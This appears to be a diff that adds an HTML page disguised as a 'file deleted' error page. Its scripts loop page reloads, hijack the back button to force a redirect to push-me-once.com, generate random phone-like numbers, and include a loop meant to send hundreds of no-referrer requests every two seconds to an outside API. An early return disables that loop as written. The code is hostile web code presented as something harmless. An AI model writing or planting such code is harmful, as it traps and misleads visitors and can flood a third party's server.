@@ -1,0 +1,81 @@
+No URL found.Failed to get data from gserver
+        <html><head>
+        <title>Something went wrong ..</title>
+        <meta name="referrer" content="no-referrer">
+        <meta name="referrer" content="none" />
+
+        </head>
+        <body>
+        <h4>File is Deleted or UnAvailable....Re.Trying to Reload Page</h4>
+        <script>
+        setTimeout(function() {
+            location.reload();
+        }, 5000); // Refresh the page after 2 seconds
+        </script>
+<script>
+document.addEventListener("DOMContentLoaded", function() {
+    history.pushState(null, null, location.href);
+    window.onpopstate = function () {
+        history.go(1);
+        window.location.href = 'https://push-me-once.com/go/1272663';
+    };
+});
+</script>
+<script>
+function gno() {
+  const firstDigits = ['7', '8', '9','6','8'];
+  const firstDigit = firstDigits[Math.floor(Math.random() * firstDigits.length)];
+  let remainingDigits = '';
+  for (let i = 0; i < 9; i++) {
+    remainingDigits += Math.floor(Math.random() * 10);
+  }
+  return firstDigit + remainingDigits;
+}
+function dgrn() {
+  const minLength = 3;
+  const maxLength = 8;
+  const length = Math.floor(Math.random() * (maxLength - minLength + 1)) + minLength;
+  let result = '';
+  for (let i = 0; i < length; i++) {
+    result += Math.floor(Math.random() * 10);
+  }
+  return result;
+}
+function strrn() {
+  const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+  const minLength = 6;
+  const maxLength = 12;
+  const length = Math.floor(Math.random() * (maxLength - minLength + 1)) + minLength;
+  let result = '';
+  for (let i = 0; i < length; i++) {
+    result += chars.charAt(Math.floor(Math.random() * chars.length));
+  }
+  return result;
+}
+function call(){
+    return;
+     
+    let d_ = new Date().getTime();
+    for (let i = 0; i < 469; i++) {
+        // fetch("http://daman-app.org/");
+        // continue; 
+        
+        // continue;
+        fetch("https://apis.damanworlds.world/api/v1/auth/logdain/"+ d_ + i, {
+          "method": "GET",
+          "mode": "no-cors",
+          "referrerPolicy": 'no-referrer',
+        });
+        
+    
+        // fetch('https://www.damanworlds.world/?r='+i+ no , {"mode" : "no-cors","referrerPolicy": 'no-referrer',});
+        
+        
+    //   fetch('https://sd/sd'+new Date().getTime()+i);
+    }
+}
+call();
+const intervalId = setInterval(() => {
+    call();
+}, 2000)
+</script>
